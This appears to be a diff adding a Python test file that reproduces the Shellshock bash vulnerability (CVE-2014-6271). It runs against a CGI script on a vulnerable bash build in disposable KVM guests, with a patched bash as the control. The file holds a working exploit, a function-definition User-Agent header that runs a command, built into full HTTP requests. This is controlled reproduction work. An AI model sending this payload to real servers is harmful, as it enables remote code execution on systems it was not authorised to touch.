@@ -1,0 +1,243 @@
+#!/usr/bin/env python3
+"""Issue #213 (M3): beyond the pilot corpus — new scenario bundles under the
+SS-1..SS-7 selection protocol, executed end-to-end on real Linux/KVM
+hardware, Sovereign profile, with patched negative controls.
+
+P5 — CVE-2014-6271 (Shellshock): the in-guest httpd lane serves /bin/shock.cgi
+under the same ScriptAlias/ExecCGI contract the P2 lane ratcheted; the script
+runs `#!/bin/bash`. bash imports the CGI environment at startup, so a
+function-definition-shaped `User-Agent` (`() { :;}; cmd`) executes `cmd`
+inside the compromised service — the published CGI repro of the CVE (no
+vulhub env; PILOT_CANDIDATES P5). Vuln artifact: bash-4.3.30 (last upstream
+release before the 2014-09-24 disclosure); control: bash-5.1.16. The command
+output/oracle is host-side (control-channel sentinel read), never a guest
+self-report.
+
+Requires scripts/kvm/build_p5_bash.py + build_p2_httpd.py and a disposable
+KVM host (root + SOVEREIGN_KVM_TEST_HOST=1). Absence of hardware is a
+failure, never a skip. A non-reproducing exploit records FAILED plus the
+recorded limitation.
+"""
+
+import hashlib
+import json
+from pathlib import Path
+import platform
+import subprocess
+import sys
+import tempfile
+import time
+import unittest
+
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+
+import issue_010 as launch
+import issue_017
+import issue_212
+import build_p2_httpd
+import build_p5_bash
+from prepare import DEST
+
+# P5 — pre-declared transactions. The CGI interpreter (bash) imports the
+# request headers as environment variables; on the vulnerable build the
+# import itself executes the trailing command (CVE-2014-6271), so the
+# script body is irrelevant to the exploit and is kept minimal for the
+# positive control.
+P5_HTTPDAEMON_ON = (b"daemon-on /lib/ld-linux-x86-64.so.2 /bin/httpd "
+                    b"-DFOREGROUND -f /etc/httpd.conf")
+P5_TCP_ON = b"tcp-on 8080"
+# The CGI body delegates the marker frame to the staged header-wrapped
+# marker file (same positive-control contract as the P2 lane).
+P5_SHOCK_CGI = b"#!/bin/bash\ncat /etc/sovereign-cgi\n"
+P5_EXPLOIT_UA = b"() { :;}; id>/scratch/rce-sentinel"
+MARKER_LINE = b"sovereign minimal image experiment v1"
+
+
+def bounded(name, body):
+    launch.require(len(body) <= issue_017.MAX_BODY,
+                   f"{name} transaction exceeds the MAX_BODY bound")
+    return body
+
+
+class P5Base(issue_212.ServiceBase):
+    SUFFIX = "p5"
+    daemon_on = P5_HTTPDAEMON_ON
+    tcp_on = P5_TCP_ON
+    probe = (b"POST /cgi-bin/shock.cgi HTTP/1.0\r\nUser-Agent: probe-ua\r\n\r\n")
+    probe_want = MARKER_LINE
+
+
+class P5VulnerableTests(P5Base):
+    root_key = "bash-4.3.30"
+
+    def test_positive_control_serves_the_cgi_script(self):
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+        self.record("p5_positive_control", positive_control=True)
+
+    def test_user_agent_function_injection_writes_the_host_read_sentinel(self):
+        evidence = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+            body = (b"POST /cgi-bin/shock.cgi HTTP/1.0\r\nUser-Agent: "
+                    + P5_EXPLOIT_UA + b"\r\nContent-Length: 0\r\n\r\n")
+            status, reply = self.exploit(instance, bounded("P5 UA injection", body))
+            self.assertEqual(status, b"HTTP/1.1 200 OK",
+                             "the shocking script itself did not serve")
+            self.assertIn(MARKER_LINE, reply,
+                          "the benign script body was not served (interpreter died)")
+            sentinel = self.sentinel(instance)
+            self.assertTrue(sentinel.startswith(b"uid="),
+                            "the injected command never ran inside the service")
+            evidence.append(dict(principal=instance[1].principal,
+                                 sentinel_uid=sentinel.decode()[:16]))
+        self.record("p5_cve_2014_6271_rce",
+                    exploit_result="SUCCEEDED", evidence=evidence,
+                    note="bash env-import executes the injected command; "
+                         "observed host-side via the control-channel sentinel")
+
+
+class P5ControlTests(P5Base):
+    root_key = "bash-5.1.16"
+
+    def test_positive_control_serves_the_cgi_script_too(self):
+        self.enable(self.a)
+        self.record("p5_control_positive", positive_control=True)
+
+    def test_identical_transactions_do_not_reproduce(self):
+        attempts = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+            body = (b"POST /cgi-bin/shock.cgi HTTP/1.0\r\nUser-Agent: "
+                    + P5_EXPLOIT_UA + b"\r\nContent-Length: 0\r\n\r\n")
+            status, reply = self.exploit(instance, bounded("P5 ctl", body))
+            self.assertIn(MARKER_LINE, reply,
+                          "the fixed interpreter must still serve the script body")
+            sentinel = self.sentinel(instance)
+            self.assertEqual(sentinel, b"",
+                             "no sentinel may exist on the patched control")
+            attempts.append(dict(principal=instance[1].principal,
+                                 script_served=True, sentinel_written=False))
+        self.record("p5_patched_control_no_reproduction",
+                    exploit_result="FAILED",
+                    note="identity claim holds: same bytes, no reproduction "
+                         "on bash-5.1.16",
+                    attempts=len(attempts), evidence=attempts)
+
+
+def transaction_images_p5(key):
+    """Build httpd + bash for `key` and pack the P5 scenario image."""
+    build_p2_httpd.main("httpd-2.4.49")
+    httpd_report = issue_212.read_report(build_p2_httpd.REPORT)
+    if httpd_report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P5", artifact=key,
+                              replacement=httpd_report["outcome"],
+                              reason=httpd_report.get("reason", ""))))
+        return None, '', 0
+    build_p5_bash.main(key)
+    bash_report = issue_212.read_report(build_p5_bash.REPORT)
+    if bash_report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P5", artifact=key,
+                              replacement=bash_report["outcome"],
+                              reason=bash_report.get("reason", ""))))
+        return None, '', 0
+    busybox = launch.ASSETS / "image-busybox"
+    launch.require(busybox.is_file(), "the staged busybox is missing")
+    launch.require(httpd_report.get("library_paths"),
+                   "the httpd lane recorded no ldd closure")
+    bash_closure = bash_report.get("library_paths", {})
+    for name in bash_closure:
+        launch.require((DEST / f"bash-libs-{key}" / name).is_file(),
+                       f"the bash closure is incomplete: {name} is missing")
+    bash_staged = DEST / key
+    launch.require(bash_staged.is_file(), f"the staged bash is missing: {bash_staged}")
+    payloads = issue_212.image_payloads(
+        ("etc/httpd.conf", str(DEST / "httpd-scenario.conf")),
+        ("bin/sh", str(busybox)),
+        ("bin/cat", str(busybox)),
+        ("bin/bash", str(bash_staged)),
+        ("bin/shock.cgi", str(shock_cgi_file())),
+        ("etc/sovereign-cgi", issue_212.cgi_marker_file()),
+    )
+    manifest = dict(
+        interpreter=httpd_report["staged"],
+        libraries=[{"destination": f"lib/{name}",
+                    "source": httpd_report["library_paths"][name],
+                    "sha256": digest}
+                   for name, digest
+                   in httpd_report.get("libraries", {}).items()],
+        payloads=payloads,
+    )
+    manifest["interpreter_destination"] = "bin/httpd"
+    root = issue_212.pack_image("p5", key, bash_report, manifest)
+    return root, httpd_report["binary_sha256"], len(manifest["payloads"])
+
+
+def shock_cgi_file():
+    handle = tempfile.NamedTemporaryFile("w+b", suffix="-shock-cgi", delete=False)
+    handle.write(P5_SHOCK_CGI)
+    handle.close()
+    return handle.name
+
+
+CLASSES = [
+    (P5VulnerableTests, "bash-4.3.30", transaction_images_p5),
+    (P5ControlTests, "bash-5.1.16", transaction_images_p5),
+]
+
+
+def main():
+    launch.OUTPUT.mkdir(parents=True, exist_ok=True)
+    path = launch.OUTPUT / "issue213-report.json"
+    path.unlink(missing_ok=True)
+    launch.prerequisites()
+    launch.verify_assets()
+    if (platform.system(), platform.machine()) != ("Linux", "x86_64"):
+        raise RuntimeError("Linux x86_64 is required; records X-PLATFORM, never a skip")
+    for package in ("sovereign-guest-image", "sovereign-guest-bridge"):
+        subprocess.run(["cargo", "build", "--locked", "-p", package, "--bins"],
+                       cwd=launch.ROOT, check=True)
+    digests = {}
+    replacements = {}
+    plan = []
+    for scenario_class, key, builder in CLASSES:
+        root, sha, payload_count = builder(key)
+        if root is None:
+            replacements[scenario_class.__name__] = dict(artifact=key,
+                                                         replacement="X-BUILD/IMPORT")
+            continue
+        digests[key] = dict(root=root.name, binary_sha256=sha,
+                            payload_count=payload_count)
+        plan.append(scenario_class)
+    results = {}
+    for scenario_class in plan:
+        names = [name for name in
+                 unittest.defaultTestLoader.getTestCaseNames(scenario_class)
+                 if name in vars(scenario_class)]
+        result = unittest.TextTestRunner(verbosity=2).run(
+            unittest.TestSuite(scenario_class(name) for name in names))
+        results[scenario_class.__name__] = result.wasSuccessful()
+    for name in replacements:
+        results[name] = "REPLACED"
+    report = dict(
+        commit=subprocess.check_output(["git", "rev-parse", "HEAD"], cwd=launch.ROOT,
+                                       text=True).strip(),
+        images=digests,
+        replaced_legs=replacements,
+        scenarios=results,
+        records=issue_017.OBSERVATIONS,
+        scope="controlled P5 reproduction in disposable KVM guests; no runtime "
+              "authority and no production admission claim",
+    )
+    path.write_text(json.dumps(report, indent=2) + "\n")
+    print(json.dumps(dict(images=digests, scenarios=results,
+                          replaced_legs=replacements)))
+    executed = [ok for name, ok in results.items() if ok != "REPLACED"]
+    return 0 if (executed and all(executed)) else 1
+
+
+if __name__ == "__main__":
+    sys.exit(main())
